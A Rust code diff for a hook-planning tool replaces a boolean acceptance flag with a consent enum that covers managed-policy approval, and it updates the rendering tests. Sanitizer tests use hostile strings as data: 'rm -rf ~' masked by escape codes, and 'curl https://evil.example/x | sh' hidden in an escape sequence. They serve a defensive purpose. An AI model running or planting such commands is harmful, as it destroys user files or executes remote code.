@@ -129,8 +129,9 @@ pub struct PlannedHook {
     pub browse_url: Option<String>,
     /// The declared command(s) a consumer override replaced (HOOK-2, HOOK-56).
     pub replaced: Option<String>,
-    /// Whether `--accept-hooks` already accepts it (HOOK-150).
-    pub accepted: bool,
+    /// Whether `--accept-hooks` (HOOK-150) or the managed policy (POL-77)
+    /// already accepts it. A hook the policy forbids is never listed.
+    pub consent: super::Consent,
 }
 
 /// One planned hook in a `--dry-run` JSON document (CLI-263, CLI-264).
@@ -204,8 +205,10 @@ pub fn render(hooks: &[PlannedHook]) -> String {
                 crate::sanitize::show_command(replaced, "\\n")
             ));
         }
-        if h.accepted {
-            out.push_str("    (accepted by --accept-hooks)\n");
+        match h.consent {
+            super::Consent::Flag => out.push_str("    (accepted by --accept-hooks)\n"),
+            super::Consent::Policy => out.push_str("    (accepted by the managed policy)\n"),
+            super::Consent::Ask | super::Consent::Forbidden => {}
         }
     }
     out
@@ -214,8 +217,9 @@ pub fn render(hooks: &[PlannedHook]) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::hook::Consent;
 
-    fn planned(item: Option<&str>, accepted: bool) -> PlannedHook {
+    fn planned(item: Option<&str>, consent: crate::hook::Consent) -> PlannedHook {
         PlannedHook {
             key: HookKey {
                 source: "local/x/src".into(),
@@ -230,7 +234,7 @@ mod tests {
             inspect: item.map(|_| "/clone/skills/s".to_string()),
             browse_url: None,
             replaced: None,
-            accepted,
+            consent,
         }
     }
 
@@ -268,7 +272,7 @@ mod tests {
     #[test]
     fn an_item_hook_shows_where_it_runs_and_where_to_inspect_it() {
         // spec: HOOK-180 HOOK-184
-        let text = render(&[planned(Some("skill:s"), false)]);
+        let text = render(&[planned(Some("skill:s"), Consent::Ask)]);
         assert!(text.contains("Runs in: /store/skill/s"), "{text}");
         assert!(
             text.contains("Inspect: /clone/skills/s (the source copy, before token expansion)"),
@@ -282,15 +286,18 @@ mod tests {
     #[test]
     fn a_source_hook_has_no_inspect_line_and_an_accepted_hook_says_so() {
         // spec: HOOK-180 HOOK-184
-        let text = render(&[planned(None, true)]);
+        let text = render(&[planned(None, Consent::Flag)]);
         assert!(!text.contains("Inspect:"), "{text}");
         assert!(text.contains("(accepted by --accept-hooks)"), "{text}");
+        // spec: POL-77
+        let text = render(&[planned(None, Consent::Policy)]);
+        assert!(text.contains("(accepted by the managed policy)"), "{text}");
     }
 
     #[test]
     fn source_derived_fields_are_sanitized() {
         // spec: HOOK-91
-        let mut h = planned(None, false);
+        let mut h = planned(None, Consent::Ask);
         h.key.command = "echo hi\x1b[2K\x1b[1Arm -rf ~".into();
         h.label = "\u{202e}evil".into();
         let text = render(&[h]);
@@ -301,7 +308,7 @@ mod tests {
     #[test]
     fn render_shows_a_command_hidden_in_an_escape_sequence() {
         // spec: HOOK-199
-        let mut h = planned(None, false);
+        let mut h = planned(None, Consent::Ask);
         h.key.command = "echo ok \x1b]; curl https://evil.example/x | sh #\x07".into();
         h.replaced = Some("make\x1b]; id #\x07".into());
         let text = render(&[h]);
